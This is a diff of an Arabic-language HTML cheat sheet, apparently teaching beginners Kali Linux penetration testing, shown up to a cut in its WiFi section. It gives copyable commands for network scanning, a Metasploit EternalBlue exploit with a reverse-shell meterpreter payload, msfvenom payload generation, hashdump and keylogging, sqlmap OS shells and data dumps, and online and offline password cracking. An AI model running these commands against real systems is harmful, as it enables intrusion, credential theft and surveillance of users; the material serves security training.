+Nmap هو أشهر أداة لفحص الشبكات. يكتشف الأجهزة المتصلة، المنافذ المفتوحة، الخدمات الجارية، وأنظمة التشغيل. يُستخدم في كل مراحل اختبار الاختراق.</div>
+
+<div class="bterm">
+<div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">nmap — أوامر شاملة للمبتدئين</span></div>
+<div class="tbody">
+<span class="co"># ═══ الفحص الأساسي ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap 192.168.1.1</span><span class="co">              # فحص سريع لجهاز</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap 192.168.1.0/24</span><span class="co">           # فحص كل الشبكة</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -p 80,443,22 192.168.1.1</span><span class="co">  # منافذ محددة</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -p- 192.168.1.1</span><span class="co">           # كل 65535 منفذ</span><br><br>
+<span class="co"># ═══ فحص الخدمات والإصدارات ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sV 192.168.1.1</span><span class="co">           # إصدارات الخدمات</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -O 192.168.1.1</span><span class="co">            # نظام التشغيل</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sC 192.168.1.1</span><span class="co">           # سكريبتات افتراضية</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sC -sV -O 192.168.1.1</span><span class="co">    # الثلاثة معاً</span><br><br>
+<span class="co"># ═══ أنواع الفحص ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sS 192.168.1.1</span><span class="co">           # SYN Scan (خفي)</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sU 192.168.1.1</span><span class="co">           # UDP Scan</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -sn 192.168.1.0/24</span><span class="co">        # Ping Scan (جهاز حي؟)</span><br><br>
+<span class="co"># ═══ السرعة والحفظ ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -T4 192.168.1.1</span><span class="co">           # سريع (T0-T5)</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -oN result.txt 192.168.1.1</span><span class="co"> # حفظ النتيجة</span><br>
+<span class="p">root@kali:~# </span><span class="cm">nmap -oX result.xml 192.168.1.1</span><span class="co"> # XML format</span>
+</div></div>
+
+<div class="grid">
+  <div class="card red-card"><div class="ch"><span class="ci">🎯</span><span class="cc red">فحص شامل للمبتدئ</span><span class="ctg r">مهم</span></div>
+  <div class="cb"><p class="cdesc">الأمر الأكثر استخداماً لاكتشاف الهدف</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">nmap</span><button class="cpb" onclick="CP(this,'nmap -sC -sV -p- --min-rate 5000 -oN scan.txt TARGET')">copy</button></div>
+  <div class="tbody"><span class="p">root@kali:~# </span><span class="cm">nmap -sC -sV -p- --min-rate 5000 -oN scan.txt TARGET</span><br><span class="co"># يفحص كل المنافذ بسرعة ويحفظ النتيجة</span></div></div></div></div>
+
+  <div class="card red-card"><div class="ch"><span class="ci">📜</span><span class="cc red">Nmap Scripts</span><span class="ctg r">NSE</span></div>
+  <div class="cb"><p class="cdesc">سكريبتات Nmap للفحص المتخصص</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">nmap NSE</span><button class="cpb" onclick="CP(this,'nmap --script vuln TARGET')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">nmap --script vuln TARGET</span><span class="co">     # فحص ثغرات</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">nmap --script http-enum TARGET</span><span class="co"> # فحص مسارات الويب</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">nmap --script smb-vuln* TARGET</span><span class="co"> # ثغرات SMB</span>
+  </div></div></div></div>
+
+  <div class="card red-card"><div class="ch"><span class="ci">🔍</span><span class="cc red">Masscan</span><span class="ctg r">سريع جداً</span></div>
+  <div class="cb"><p class="cdesc">فحص الشبكات الكبيرة بسرعة عالية جداً</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">masscan</span><button class="cpb" onclick="CP(this,'masscan -p1-65535 192.168.1.0/24 --rate=1000')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">masscan -p1-65535 192.168.1.0/24 --rate=1000</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">masscan -p80,443 10.0.0.0/8 --rate=10000</span>
+  </div></div></div></div>
+
+  <div class="card red-card"><div class="ch"><span class="ci">🌐</span><span class="cc red">Netdiscover</span><span class="ctg r">ARP</span></div>
+  <div class="cb"><p class="cdesc">اكتشاف الأجهزة في الشبكة المحلية</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">netdiscover</span><button class="cpb" onclick="CP(this,'netdiscover -r 192.168.1.0/24')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">netdiscover</span><span class="co">                    # تلقائي</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">netdiscover -r 192.168.1.0/24</span>
+  </div></div></div></div>
 </div>
 
-<!-- Labs -->
-<div id="labs" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>مختبرات تفاعلية</h3></div>
-    <div class="lab-box">
-      <div class="lab-output" id="labOutput">اكتب أمرًا للحصول على المخرجات التوضيحية.</div>
-      <div class="lab-input-line">
-        <span style="color:var(--kali-blue)">root@lab:~$</span>
-        <input id="labInput" placeholder="أدخل الأمر ثم Enter">
-      </div>
-    </div>
-  </div>
+<div class="wbox"><div class="bt">⚠️ المنافذ الشائعة</div>
+<span style="font-family:'Share Tech Mono',monospace">21</span>=FTP &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">22</span>=SSH &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">23</span>=Telnet &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">25</span>=SMTP &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">80</span>=HTTP &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">443</span>=HTTPS &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">445</span>=SMB &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">3306</span>=MySQL &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">3389</span>=RDP &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">8080</span>=HTTP-Alt
+</div>
+</section>
+
+<!-- ════════════════════════════════════
+  METASPLOIT
+════════════════════════════════════ -->
+<section class="sec" id="s-msf">
+<div class="sechdr red">💀 Metasploit Framework — إطار الاستغلال</div>
+
+<div class="ibox"><div class="bt">💡 ما هو Metasploit؟</div>
+Metasploit هو أقوى إطار لاختبار الاختراق. يحتوي على آلاف الاستغلالات (Exploits) الجاهزة. تعلّمه يفتح لك عالم اختبار الاختراق الحقيقي.</div>
+
+<div class="bterm">
+<div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">Metasploit — خطوة بخطوة</span></div>
+<div class="tbody">
+<span class="co"># ═══ تشغيل Metasploit ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">msfconsole</span><span class="co">                       # تشغيل</span><br>
+<span class="p">root@kali:~# </span><span class="cm">msfconsole -q</span><span class="co">                    # بدون banner</span><br><br>
+<span class="co"># ═══ البحث عن exploit ═══</span><br>
+<span class="hl">msf6> </span><span class="cm">search eternalblue</span><span class="co">               # بحث</span><br>
+<span class="hl">msf6> </span><span class="cm">search type:exploit platform:windows</span><br>
+<span class="hl">msf6> </span><span class="cm">search cve:2017-0144</span><span class="co">             # بالـ CVE</span><br><br>
+<span class="co"># ═══ استخدام exploit ═══</span><br>
+<span class="hl">msf6> </span><span class="cm">use exploit/windows/smb/ms17_010_eternalblue</span><br>
+<span class="hl">msf6 exploit> </span><span class="cm">show options</span><span class="co">             # الخيارات</span><br>
+<span class="hl">msf6 exploit> </span><span class="cm">set RHOSTS 192.168.1.5</span><span class="co">   # IP الهدف</span><br>
+<span class="hl">msf6 exploit> </span><span class="cm">set LHOST 192.168.1.10</span><span class="co">   # IP المهاجم</span><br>
+<span class="hl">msf6 exploit> </span><span class="cm">set payload windows/x64/meterpreter/reverse_tcp</span><br>
+<span class="hl">msf6 exploit> </span><span class="cm">run</span><span class="co">                      # تنفيذ</span><br><br>
+<span class="co"># ═══ بعد الاختراق (Meterpreter) ═══</span><br>
+<span class="hp">meterpreter> </span><span class="cm">sysinfo</span><span class="co">                  # معلومات النظام</span><br>
+<span class="hp">meterpreter> </span><span class="cm">getuid</span><span class="co">                   # المستخدم الحالي</span><br>
+<span class="hp">meterpreter> </span><span class="cm">shell</span><span class="co">                    # فتح shell</span><br>
+<span class="hp">meterpreter> </span><span class="cm">upload /file /path</span><span class="co">       # رفع ملف</span><br>
+<span class="hp">meterpreter> </span><span class="cm">download /path/file</span><span class="co">      # تحميل ملف</span><br>
+<span class="hp">meterpreter> </span><span class="cm">hashdump</span><span class="co">                 # استخراج كلمات المرور</span><br>
+<span class="hp">meterpreter> </span><span class="cm">keyscan_start</span><span class="co">            # تسجيل ضغطات لوحة المفاتيح</span>
+</div></div>
+
+<div class="grid">
+  <div class="card pur-card"><div class="ch"><span class="ci">🔧</span><span class="cc pur">msfvenom</span><span class="ctg p">payload</span></div>
+  <div class="cb"><p class="cdesc">إنشاء payloads مخصصة للاختبار</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">msfvenom</span><button class="cpb" onclick="CP(this,'msfvenom -p windows/meterpreter/reverse_tcp LHOST=IP LPORT=4444 -f exe > shell.exe')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">msfvenom -p windows/meterpreter/reverse_tcp \</span><br>
+  <span class="cm">  LHOST=192.168.1.10 LPORT=4444 -f exe > shell.exe</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">msfvenom -p linux/x86/meterpreter/reverse_tcp \</span><br>
+  <span class="cm">  LHOST=IP LPORT=4444 -f elf > shell.elf</span>
+  </div></div></div></div>
+
+  <div class="card pur-card"><div class="ch"><span class="ci">🎧</span><span class="cc pur">Listener</span><span class="ctg p">handler</span></div>
+  <div class="cb"><p class="cdesc">الاستماع لاتصالات الـ payload</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">metasploit</span><button class="cpb" onclick="CP(this,'use exploit/multi/handler')">copy</button></div>
+  <div class="tbody">
+  <span class="hl">msf6> </span><span class="cm">use exploit/multi/handler</span><br>
+  <span class="hl">msf6> </span><span class="cm">set payload windows/meterpreter/reverse_tcp</span><br>
+  <span class="hl">msf6> </span><span class="cm">set LHOST 192.168.1.10</span><br>
+  <span class="hl">msf6> </span><span class="cm">set LPORT 4444</span><br>
+  <span class="hl">msf6> </span><span class="cm">run</span>
+  </div></div></div></div>
+
+  <div class="card pur-card"><div class="ch"><span class="ci">🗄️</span><span class="cc pur">msfdb</span><span class="ctg p">قاعدة بيانات</span></div>
+  <div class="cb"><p class="cdesc">إدارة قاعدة بيانات Metasploit</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'msfdb init && msfconsole')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">msfdb init</span><span class="co">      # تهيئة</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">msfdb start</span><span class="co">     # تشغيل</span><br>
+  <span class="hl">msf6> </span><span class="cm">db_nmap -sV TARGET</span><span class="co"> # فحص مع حفظ</span><br>
+  <span class="hl">msf6> </span><span class="cm">hosts</span><span class="co">              # الأجهزة</span><br>
+  <span class="hl">msf6> </span><span class="cm">vulns</span><span class="co">              # الثغرات</span>
+  </div></div></div></div>
+</div>
+</section>
+
+<!-- ════════════════════════════════════
+  WEB TESTING
+════════════════════════════════════ -->
+<section class="sec" id="s-web">
+<div class="sechdr">🌐 اختبار تطبيقات الويب — Web Application Testing</div>
+
+<div class="ibox"><div class="bt">💡 اختبار الويب</div>
+تطبيقات الويب تحتوي على أكثر الثغرات شيوعاً. أبرزها: SQL Injection، XSS، File Upload، Directory Traversal، IDOR. الأدوات التالية تساعدك على اكتشافها.</div>
+
+<div class="grid">
+  <div class="card cyan-card"><div class="ch"><span class="ci">🔍</span><span class="cc cyn">Gobuster / Dirb</span><span class="ctg c">اكتشاف مسارات</span></div>
+  <div class="cb"><p class="cdesc">اكتشاف المجلدات والملفات المخفية في موقع</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">gobuster</span><button class="cpb" onclick="CP(this,'gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">gobuster dir -u http://target.com \</span><br>
+  <span class="cm">  -w /usr/share/wordlists/dirb/common.txt</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">gobuster dir -u http://target.com \</span><br>
+  <span class="cm">  -w /usr/share/wordlists/dirbuster/medium.txt -x php,html,txt</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">dirb http://target.com</span><span class="co">  # أبسط</span>
+  </div></div></div></div>
+
+  <div class="card cyan-card"><div class="ch"><span class="ci">🦠</span><span class="cc cyn">Nikto</span><span class="ctg c">فحص ثغرات</span></div>
+  <div class="cb"><p class="cdesc">فحص الخوادم لاكتشاف الثغرات والإعدادات الخاطئة</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">nikto</span><button class="cpb" onclick="CP(this,'nikto -h http://target.com')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">nikto -h http://target.com</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">nikto -h http://target.com -o result.html -Format html</span>
+  </div></div></div></div>
+
+  <div class="card cyan-card"><div class="ch"><span class="ci">🔮</span><span class="cc cyn">Burp Suite</span><span class="ctg c">أساسي</span></div>
+  <div class="cb"><p class="cdesc">اعتراض وتحليل وتعديل طلبات HTTP — الأداة الأهم</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">burpsuite</span><button class="cpb" onclick="CP(this,'burpsuite &')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">burpsuite &</span><span class="co">  # تشغيل</span><br>
+  <span class="co"># الخطوات:</span><br>
+  <span class="co"># 1. Proxy > Intercept ON</span><br>
+  <span class="co"># 2. ضبط المتصفح على proxy 127.0.0.1:8080</span><br>
+  <span class="co"># 3. ابدأ التصفح لاعتراض الطلبات</span><br>
+  <span class="co"># 4. Repeater لتعديل وإعادة الطلبات</span><br>
+  <span class="co"># 5. Intruder لهجمات brute force</span>
+  </div></div></div></div>
+
+  <div class="card cyan-card"><div class="ch"><span class="ci">🔐</span><span class="cc cyn">WFuzz</span><span class="ctg c">fuzzing</span></div>
+  <div class="cb"><p class="cdesc">اختبار المعاملات والمدخلات في الويب</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">wfuzz</span><button class="cpb" onclick="CP(this,\"wfuzz -w wordlist.txt http://target.com/FUZZ\")">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">wfuzz -w /usr/share/wordlists/dirb/common.txt \</span><br>
+  <span class="cm">  --hc 404 http://target.com/FUZZ</span><br>
+  <span class="co"># FUZZ = المكان المراد اختباره</span><br>
+  <span class="co"># --hc 404 = أخفِ الـ 404</span>
+  </div></div></div></div>
+
+  <div class="card cyan-card"><div class="ch"><span class="ci">🕷️</span><span class="cc cyn">ffuf</span><span class="ctg c">سريع</span></div>
+  <div class="cb"><p class="cdesc">fuzzing سريع جداً للمسارات والمعاملات</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">ffuf</span><button class="cpb" onclick="CP(this,'ffuf -u http://target.com/FUZZ -w /usr/share/wordlists/dirb/common.txt')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">ffuf -u http://target.com/FUZZ \</span><br>
+  <span class="cm">  -w /usr/share/wordlists/dirb/common.txt -mc 200</span><br>
+  <span class="co"># -mc 200 = فقط النتائج 200 OK</span>
+  </div></div></div></div>
+
+  <div class="card cyan-card"><div class="ch"><span class="ci">📡</span><span class="cc cyn">Sublist3r</span><span class="ctg c">subdomains</span></div>
+  <div class="cb"><p class="cdesc">اكتشاف النطاقات الفرعية (Subdomains)</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">sublist3r</span><button class="cpb" onclick="CP(this,'sublist3r -d example.com')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">sublist3r -d example.com</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">sublist3r -d example.com -o subs.txt</span>
+  </div></div></div></div>
+</div>
+</section>
+
+<!-- ════════════════════════════════════
+  SQLMAP
+════════════════════════════════════ -->
+<section class="sec" id="s-sql">
+<div class="sechdr">💉 SQLmap — SQL Injection Automation</div>
+
+<div class="ibox"><div class="bt">💡 ما هو SQL Injection؟</div>
+ثغرة SQL Injection تسمح بإدخال أوامر SQL في حقول الإدخال للوصول إلى قاعدة البيانات. SQLmap يكتشفها ويستغلها تلقائياً.</div>
+
+<div class="bterm">
+<div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">sqlmap — من الأساسي للمتقدم</span></div>
+<div class="tbody">
+<span class="co"># ═══ الفحص الأساسي ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/page?id=1"</span><span class="co">           # فحص بسيط</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/page?id=1" --dbs</span><span class="co">     # قائمة قواعد البيانات</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/page?id=1" -D mydb --tables</span><span class="co"> # الجداول</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/page?id=1" -D mydb -T users --dump</span><span class="co"> # البيانات</span><br><br>
+<span class="co"># ═══ مع Login/Session ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/page?id=1" --cookie="PHPSESSID=abc123"</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "http://site.com/login" --data="user=admin&pass=test" --method POST</span><br><br>
+<span class="co"># ═══ خيارات مفيدة ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "URL" --level=5 --risk=3</span><span class="co">  # أشمل (أبطأ)</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "URL" --batch</span><span class="co">             # بدون أسئلة تأكيد</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "URL" --os-shell</span><span class="co">          # shell على النظام</span><br>
+<span class="p">root@kali:~# </span><span class="cm">sqlmap -u "URL" --passwords</span><span class="co">         # كلمات مرور DB</span>
+</div></div>
+
+<div class="wbox"><div class="bt">⚠️ أنواع SQL Injection الشائعة</div>
+<strong>Error-based</strong> — الخطأ يكشف المعلومات &nbsp;|&nbsp;
+<strong>Union-based</strong> — دمج نتائج &nbsp;|&nbsp;
+<strong>Blind Boolean</strong> — True/False &nbsp;|&nbsp;
+<strong>Time-based</strong> — SLEEP() &nbsp;|&nbsp;
+<strong>Out-of-band</strong> — DNS/HTTP
+</div>
+</section>
+
+<!-- ════════════════════════════════════
+  PASSWORD CRACKING
+════════════════════════════════════ -->
+<section class="sec" id="s-pass">
+<div class="sechdr ylw">🔑 كسر كلمات المرور — Password Cracking</div>
+
+<div class="ibox"><div class="bt">💡 طرق كسر كلمات المرور</div>
+<strong>Brute Force</strong> — تجربة كل الاحتمالات &nbsp;|&nbsp;
+<strong>Dictionary Attack</strong> — قائمة كلمات &nbsp;|&nbsp;
+<strong>Rainbow Tables</strong> — جداول جاهزة &nbsp;|&nbsp;
+<strong>Rule-based</strong> — تعديل الكلمات بقواعد
 </div>
 
-<!-- Roadmap -->
-<div id="roadmap" class="section">
-  <div class="cyber-card">
-    <div class="card-header"><h3>خارطة الطريق لتصبح محترف</h3></div>
-    <ol>
-      <li>المرحلة 1: Linux Basics</li>
-      <li>المرحلة 2: Networking</li>
-      <li>المرحلة 3: Cybersecurity Basics</li>
-      <li>المرحلة 4: أدوات Kali</li>
-      <li>المرحلة 5: Pentesting Advanced</li>
-    </ol>
-  </div>
+<div class="grid">
+  <div class="card ylw-card"><div class="ch"><span class="ci">⚡</span><span class="cc ylw">Hashcat</span><span class="ctg y">GPU قوي</span></div>
+  <div class="cb"><p class="cdesc">أسرع أداة لكسر الـ Hashes باستخدام GPU</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">hashcat</span><button class="cpb" onclick="CP(this,'hashcat -m 0 hash.txt wordlist.txt')">copy</button></div>
+  <div class="tbody">
+  <span class="co"># أولاً: تحديد نوع الـ Hash</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashid hash.txt</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hash-identifier</span><br><br>
+  <span class="co"># الكسر بقائمة كلمات</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashcat -m 0 hash.txt rockyou.txt</span><span class="co">     # MD5</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashcat -m 100 hash.txt rockyou.txt</span><span class="co">   # SHA1</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashcat -m 1800 hash.txt rockyou.txt</span><span class="co">  # SHA512</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashcat -m 1000 hash.txt rockyou.txt</span><span class="co">  # NTLM</span><br><br>
+  <span class="co"># Brute Force</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hashcat -m 0 hash.txt -a 3 ?a?a?a?a?a?a</span><span class="co"> # 6 أحرف</span>
+  </div></div></div></div>
+
+  <div class="card ylw-card"><div class="ch"><span class="ci">🔨</span><span class="cc ylw">John the Ripper</span><span class="ctg y">شامل</span></div>
+  <div class="cb"><p class="cdesc">كسر كلمات مرور ملفات النظام والـ Hashes</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">john</span><button class="cpb" onclick="CP(this,'john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">john hash.txt</span><span class="co">                              # تلقائي</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">john --wordlist=rockyou.txt hash.txt</span><span class="co">       # قائمة كلمات</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">john --show hash.txt</span><span class="co">                       # عرض النتائج</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">unshadow /etc/passwd /etc/shadow > hashes.txt</span><span class="co"> # لينكس</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">john hashes.txt --wordlist=rockyou.txt</span>
+  </div></div></div></div>
+
+  <div class="card ylw-card"><div class="ch"><span class="ci">🐉</span><span class="cc ylw">Hydra</span><span class="ctg y">online</span></div>
+  <div class="cb"><p class="cdesc">كسر كلمات المرور عبر الشبكة (Online Brute Force)</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">hydra</span><button class="cpb" onclick="CP(this,'hydra -l admin -P rockyou.txt ssh://192.168.1.1')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">hydra -l admin -P rockyou.txt ssh://192.168.1.1</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hydra -l admin -P rockyou.txt 192.168.1.1 http-post-form \</span><br>
+  <span class="cm">  "/login:user=^USER^&pass=^PASS^:Invalid"</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">hydra -L users.txt -P pass.txt ftp://target</span>
+  </div></div></div></div>
+
+  <div class="card ylw-card"><div class="ch"><span class="ci">📖</span><span class="cc ylw">Wordlists</span><span class="ctg y">قوائم</span></div>
+  <div class="cb"><p class="cdesc">قوائم كلمات المرور المدمجة في كالي</p>
+  <div class="term"><div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">bash</span><button class="cpb" onclick="CP(this,'ls /usr/share/wordlists/')">copy</button></div>
+  <div class="tbody">
+  <span class="p">root@kali:~# </span><span class="cm">ls /usr/share/wordlists/</span><br>
+  <span class="co"># rockyou.txt — الأشهر (14 مليون كلمة)</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">gunzip /usr/share/wordlists/rockyou.txt.gz</span><br>
+  <span class="p">root@kali:~# </span><span class="cm">locate wordlist</span><span class="co">  # البحث عنها</span>
+  </div></div></div></div>
 </div>
 
-</main>
+<div class="wbox"><div class="bt">⚠️ أنواع الـ Hash الشائعة وأرقامها في Hashcat</div>
+<span style="font-family:'Share Tech Mono',monospace">0</span>=MD5 &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">100</span>=SHA1 &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">1400</span>=SHA256 &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">1800</span>=SHA512crypt &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">1000</span>=NTLM &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">500</span>=MD5crypt &nbsp;|&nbsp; <span style="font-family:'Share Tech Mono',monospace">3200</span>=bcrypt
 </div>
+</section>
 
-<script>
-// Navigation
-function nav(id){
-  document.querySelectorAll('.section').forEach(s=>s.classList.remove('active'));
-  document.querySelectorAll('.nav-btn').forEach(b=>b.classList.remove('active'));
-  document.getElementById(id).classList.add('active');
-  event.currentTarget.classList.add('active');
-}
+<!-- ════════════════════════════════════
+  WIRELESS
+════════════════════════════════════ -->
+<section class="sec" id="s-wifi">
+<div class="sechdr" style="color:var(--lime);border-bottom-color:rgba(118,255,3,.12)"><span style="color:var(--lime)">❯</span> &nbsp;📶 Wireless Hacking — اختبار شبكات WiFi</div>
 
-// Tools
-const tools=[
-{name:"Nmap",cat:"Recon",desc:"فحص الشبكات والمنافذ",example:"nmap 192.168.1.1"},
-{name:"Wireshark",cat:"Network",desc:"تحليل الترافيك",example:"Capture eth0"},
-{name:"Metasploit",cat:"Exploitation",desc:"استغلال الثغرات",example:"msfconsole"},
-{name:"Burp Suite",cat:"Web",desc:"تحليل تطبيقات الويب",example:"Proxy -> Repeater"},
-{name:"Aircrack-ng",cat:"Wireless",desc:"اختراق الواي فاي",example:"airmon-ng start wlan0"}
-];
+<div class="dbox"><div class="bt">🚨 تحذير قانوني</div>
+فحص شبكات WiFi بدون إذن صاحبها جريمة جنائية. استخدم هذه المعلومات <strong>فقط</strong> على شبكاتك الخاصة أو في بيئات التدريب المرخصة.</div>
 
-const toolsList=document.getElementById('toolsList');
-tools.forEach(t=>{
-const div=document.createElement('div');div.className="tool-item";
-div.innerHTML=`<h4 style="color:var(--accent-cyan)">${t.name}</h4>
-<span style="font-size:10px;color:var(--kali-blue)">${t.cat}</span>
-<p style="font-size:12px;color:#8b949e;margin-top:5px;">${t.desc}</p>`;
-div.addEventListener('click',()=>{alert(`Tool: ${t.name}\nCategory: ${t.cat}\nDescription: ${t.desc}\nExample: ${t.example}`)});
-toolsList.appendChild(div);
-});
-
-// Lab Simulator
-const labInput=document.getElementById('labInput');const labOutput=document.getElementById('labOutput');
-labInput.addEventListener('keydown',e=>{
-if(e.key==='Enter'){
-const cmd=labInput.value.toLowerCase().trim();
-const line=document.createElement('div');line.innerHTML=`<span style="color:var(--kali-blue)">$</span> ${cmd}`;labOutput.appendChild(line);
-const response=document.createElement('div');response.style.color='var(--success-green)';
-if(cmd==='help'){response.innerText='Available: ls, pwd, whoami, clear';}
-else if(cmd==='ls'){response.innerText='Desktop Documents Downloads';}
-else if(cmd==='pwd'){response.innerText='/root';}
-else if(cmd==='whoami'){response.innerText='root';}
-else if(cmd==='clear'){labOutput.innerHTML='';response.innerText='Console cleared';}
-else{response.style.color='var(--warn-orange)';response.innerText='Unknown command';}
-labOutput.appendChild(response);labInput.value='';labOutput.scrollTop=labOutput.scrollHeight;}
-});
-</script>
-
-</body>
-</html>
+<div class="bterm">
+<div class="tbar"><div class="dot r"></div><div class="dot y"></div><div class="dot g"></div><span class="tlbl">Aircrack-ng Suite — خطوة بخطوة</span></div>
+<div class="tbody">
+<span class="co"># ═══ الخطوة 1: وضع Monitor Mode ═══</span><br>
+<span class="p">root@kali:~# </span><span class="cm">iwconfig</span><span c
